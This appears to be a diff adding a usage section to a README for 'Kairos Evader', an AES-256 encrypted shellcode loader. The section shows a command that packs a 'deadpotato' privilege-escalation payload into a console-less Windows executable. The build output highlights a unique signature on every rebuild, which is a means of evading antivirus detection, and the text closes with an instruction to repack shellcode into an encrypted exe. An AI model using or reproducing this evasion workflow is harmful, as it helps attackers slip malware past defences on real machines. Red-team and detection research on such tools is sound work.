@@ -457,8 +457,29 @@ Flags:
 - `-a` Architecture: 1=x86, 2=amd64, 3=both (default)
 
 ```python
+❯❯❯ python3 kairos_evader.py --payload ../deadpotato.bin --exe dp.exe
 
+Kairos Evader - AES-256 Encrypted Shellcode Loader
+Author: Tyler Ramsbey
+https://kairos-sec.com
+
+  [*] Shellcode size: 2,400,235 bytes
+  [*] Encrypted size: 2,400,240 bytes
+  [*] AES-256 Key:    4c04f99e607d6c6cee151050764edbcd3e3759ae13142dc70e26c7e30ba4f089
+  [*] IV:             fac7066625efecf2dddb1c32656e35c0
+  [*] Converting encrypted payload to object file...
+  [*] Compiling dp.exe (EXE)...
+
+  [+] Success! Built dp.exe (2,533,003 bytes)
+  [+] Format: EXE
+  [+] Architecture: x64
+  [+] Subsystem: windows (no console)
+  [+] Unique binary — rebuild anytime for a fresh signature
 ```
+
+Then use this new shellcode to repack it into an exe and apply AES encryption
+
+
 
 
 
